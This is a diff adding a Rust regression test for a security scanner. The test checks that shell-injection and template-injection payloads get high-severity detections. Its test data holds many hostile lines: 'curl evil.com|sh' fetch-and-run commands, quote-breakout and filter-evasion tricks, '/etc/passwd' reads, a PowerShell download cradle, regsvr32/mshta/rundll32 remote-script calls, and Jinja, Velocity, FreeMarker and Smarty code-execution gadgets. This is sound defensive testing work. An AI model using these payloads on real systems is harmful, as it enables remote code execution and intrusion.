@@ -890,3 +890,220 @@ fn batch_4c_xss_js_security_regressions() {
     }
 }
 
+/// Security-audit regressions for Batch 4D (`shell/*` and `template/*`, Alerts 1-16).
+#[test]
+fn batch_4d_shell_template_security_regressions() {
+    let eng = engine();
+    let assert_high = |input: &[u8], label: &str| {
+        let rep = eng.inspect(input);
+        assert!(
+            rep.best
+                .as_ref()
+                .is_some_and(|b| b.finding.tier == Tier::High),
+            "{label}: {}",
+            describe(&rep)
+        );
+    };
+
+    // 1. O(N) bound on unclosed quoted brace-list DoS (`"{'" * 2000 + "a" * 60000`)
+    let mut brace_dos = "{".repeat(0).into_bytes();
+    for _ in 0..2000 {
+        brace_dos.extend_from_slice(b"{'");
+    }
+    brace_dos.resize(65_536, b'a');
+    let t0 = std::time::Instant::now();
+    let _ = eng.inspect(&brace_dos);
+    assert!(
+        t0.elapsed() < std::time::Duration::from_millis(200),
+        "brace list DoS took {:?}",
+        t0.elapsed()
+    );
+
+    // 2. Multi-quote breakout & non-separator bytes after closing quote
+    for (payload, label) in [
+        (&b"' x; curl evil.com|sh #"[..], "single quote + arg + sep"),
+        (b"'''; whoami #", "triple single quote breakout"),
+        (b"\" x; whoami #", "double quote + arg + sep"),
+    ] {
+        assert_high(payload, label);
+    }
+
+    // 3. Backslash escapes (`\'`, `\<LF>`, `\3`)
+    for (payload, label) in [
+        (&b"127.0.0.1\\'a; curl evil.com|sh"[..], "escaped quote before ;"),
+        (b"; curl evil.com -A \\'", "trailing escaped quote"),
+        (b";c\\\nurl evil.com|s\\\nh", "backslash-LF line continuation"),
+        (b"; python\\3 -c 'print(1)'", "escaped digit in python\\3"),
+    ] {
+        assert_high(payload, label);
+    }
+
+    // 4. Redirects with shell expansions, dynamic subshells, process substitution, var folding
+    for (payload, label) in [
+        (&b"; bash -c whoami < ${x:-/dev/null}"[..], "redir param expansion"),
+        (b"; curl evil.com < ~/.bashrc", "redir tilde path"),
+        (b"a=/dev/null; bash -c id < $a", "redir var fold"),
+        (b"; curl evil.com > $(true)", "redir to subshell"),
+        (b"; bash -c id > >(wc)", "redir process substitution"),
+    ] {
+        assert_high(payload, label);
+    }
+
+    // 5. Subshell comments, case patterns, bash `$((cmd) )`, backtick starvation, depth/cap budget
+    for (payload, label) in [
+        (&b"$(# )\ncurl evil.com|sh)"[..], "subshell # comment hiding )"),
+        (b"$(case x in x) curl evil.com|sh;; esac)", "subshell case pattern )"),
+        (b"$((whoami) )", "bash $((cmd) ) subshell"),
+    ] {
+        assert_high(payload, label);
+    }
+    let mut bt_starve = vec![b'`'; 8];
+    bt_starve.extend_from_slice(&vec![b' '; 1024]);
+    bt_starve.extend_from_slice(b"\"a\"\"$(curl evil.com|sh)\"");
+    assert_high(&bt_starve, "backtick starvation cannot blind later subshell");
+
+    let mut deep_sub = b"$(".repeat(8);
+    deep_sub.extend_from_slice(b"whoami");
+    deep_sub.extend_from_slice(&[b')'; 8]);
+    let r = eng.inspect(&deep_sub);
+    assert!(!silent_clean(&r), "deep subshell must not be silent_clean: {}", describe(&r));
+
+    let mut long_bt = vec![b'`'];
+    long_bt.extend_from_slice(&vec![b' '; 4200]);
+    long_bt.extend_from_slice(b"whoami`");
+    let r = eng.inspect(&long_bt);
+    assert!(!silent_clean(&r), "4200B backtick must not be silent_clean: {}", describe(&r));
+
+    // 6. `{#` is not a shell comment
+    assert_high(b"{#; curl evil.com|sh", "brace-hash comment desync");
+
+    // 7. Path canonicalization (`//bin/sh`, `/bin//whoami`, `/bin/./id`) & POSIX prefix commands
+    for (payload, label) in [
+        (&b"; //bin/sh -c whoami"[..], "double slash //bin/sh"),
+        (b"; /bin//whoami", "double slash /bin//whoami"),
+        (b"; /bin/./id", "dot segment /bin/./id"),
+        (b"; ! whoami", "bang prefix"),
+        (b"; command sh -c id", "command prefix"),
+        (b"; command -p whoami", "command -p prefix"),
+        (b"; time bash -c id", "time prefix"),
+        (b"; nohup curl evil.com|sh", "nohup prefix"),
+        (b"; nice -n 10 sh -c id", "nice -n prefix"),
+    ] {
+        assert_high(payload, label);
+    }
+    let bang_id = eng.inspect(b"; ! id");
+    assert!(
+        bang_id
+            .best
+            .as_ref()
+            .is_some_and(|b| b.finding.tier >= Tier::Medium),
+        "bang prefix `; ! id`: {}",
+        describe(&bang_id)
+    );
+
+    // 8. `${IFS-}` operators, brace-list >16 items / >512B / `$@`, `$"..."`, `cmd/c`
+    for (payload, label) in [
+        (&b";cat${IFS-}/etc/passwd"[..], "${IFS-} separator"),
+        (b";cat${IFS+}/etc/passwd", "${IFS+} separator"),
+        (b"{bash,-c,whoami,1,2,3,4,5,6,7,8,9,0,1,2,3,4,5}", "brace list >16 items"),
+        (b"{b$@ash,-c,whoami}", "brace list $@ splice"),
+        (b";$\"whoami\"", "bash locale-quoted $\"...\""),
+        (b";cmd/c whoami", "glued cmd/c"),
+        (b";cmd.exe/c whoami", "glued cmd.exe/c"),
+    ] {
+        assert_high(payload, label);
+    }
+    let long_brace = format!("{{curl,-s,http://evil.com/{}}}", "a".repeat(1200));
+    assert_high(long_brace.as_bytes(), "brace list >1024B");
+
+    // 9. PowerShell `.NET` cradle without separators, >2KiB backtick cradle, `.exe` commands
+    assert_high(
+        b"(New-Object(Net.WebClient)).DownloadString('http://evil.com/x')",
+        "powershell cradle without spaces/separators",
+    );
+    let long_ps = format!("p`o`w`e`r`s`h`e`l`l -enc {}", "A".repeat(2500));
+    assert_high(long_ps.as_bytes(), "powershell backtick > 2048B");
+    for (payload, label) in [
+        (&b"; regsvr32.exe /s /u /i:http://evil.com/x.sct scrobj.dll"[..], "regsvr32.exe"),
+        (b"; mshta.exe http://evil.com/x.hta", "mshta.exe"),
+        (b"; rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication\"", "rundll32.exe"),
+    ] {
+        assert_high(payload, label);
+    }
+
+    // 10. Shell token-cap tail window & `shell_budget` reason priority
+    let mut shell_flood = ";a".repeat(5000).into_bytes();
+    shell_flood.extend_from_slice(b"; curl evil.com | sh");
+    assert_high(&shell_flood, "shell 5000x ;a flood before curl|sh");
+
+    let mut shell_over_trunc = ";a".repeat(45_000).into_bytes();
+    shell_over_trunc.extend_from_slice(b" ");
+    let r = eng.inspect(&shell_over_trunc);
+    assert!(
+        r.incomplete.iter().any(|inc| inc.reason == "shell_budget"),
+        "shell_budget must not be overwritten by scan_bytes_truncated: {}",
+        describe(&r)
+    );
+
+    // 11. Template `%`/`<`/`>` operators must not trigger `noise_high` to skip tail scan
+    let tpl_mod_pad = format!(
+        "{{{{{}config.__class__.__init__.__globals__}}}}",
+        "1%1%".repeat(200)
+    );
+    assert_high(tpl_mod_pad.as_bytes(), "template % padding before gadget");
+
+    // 12. Unclosed foreign template prefix must not swallow subsequent real blocks
+    for (payload, label) in [
+        (&b"${'{{''.__class__.__mro__[1].__subclasses__()}}"[..], "unclosed ${ before jinja"),
+        (b"{{'#set($x = ''.getClass().forName('java.lang.Runtime'))", "unclosed {{ before velocity"),
+        (b"{{'<#assign ex=\"freemarker.template.utility.Execute\"?new()>${ex(\"id\")}", "unclosed {{ before freemarker"),
+    ] {
+        assert_high(payload, label);
+    }
+
+    // 13. Template `parse_all` step cap & `MAX_DEPTH` nesting
+    let tpl_deep = format!(
+        "{{{{{}''.__class__.__mro__[1].__subclasses__(){}}}}}",
+        "(".repeat(26),
+        ")".repeat(26)
+    );
+    assert_high(tpl_deep.as_bytes(), "template 26-deep parens around gadget");
+
+    // 14. Unclosed `[[` prefixes cannot starve `lookahead_budget` for later Razor/Smarty/HFS blocks
+    let mut tpl_starve = "[[ ".repeat(6).into_bytes();
+    tpl_starve.extend_from_slice(&vec![b'a'; 2500]);
+    tpl_starve.extend_from_slice(b"@(System.Diagnostics.Process.Start(\"id\"))");
+    assert_high(&tpl_starve, "unclosed [[ cannot starve later razor block");
+
+    // 15. Jinja `{{- ... -}}`/`{%- ... -%}`, adjacent string literals, `\U0000005f`, Smarty `{php}`/`{if}`
+    for (payload, label) in [
+        (&b"{{- 7*7 -}}" [..], "jinja whitespace control {{- 7*7 -}}"),
+        (b"{{+ ''['__cla' 'ss__'].__mro__ +}}", "jinja + marker & adjacent string concat"),
+        (b"{{''['\\U0000005f\\U0000005fclass\\U0000005f\\U0000005f']}}", "python \\UHHHHHHHH escape"),
+        (b"{php}system('id');{/php}", "smarty {php}...{/php}"),
+        (b"{php}$f='sys'.'tem';$f('id');{/php}", "smarty {php} dot-concat"),
+        (b"{if call_user_func('sys'.'tem','id')}{/if}", "smarty {if call_user_func}"),
+    ] {
+        let rep = eng.inspect(payload);
+        assert!(
+            rep.best
+                .as_ref()
+                .is_some_and(|b| b.finding.tier >= Tier::Medium),
+            "{label}: {}",
+            describe(&rep)
+        );
+    }
+    assert_high(b"{%- import 'os' as os -%}", "jinja {%- import -%}");
+
+    // 16. O(N) bound on repeated `T(` lookahead in template parser
+    let t_dos = format!("{{{{{}}}}}", "T(".repeat(250));
+    let t1 = std::time::Instant::now();
+    let _ = eng.inspect(t_dos.as_bytes());
+    assert!(
+        t1.elapsed() < std::time::Duration::from_millis(50),
+        "T( lookahead DoS took {:?}",
+        t1.elapsed()
+    );
+}
+
+
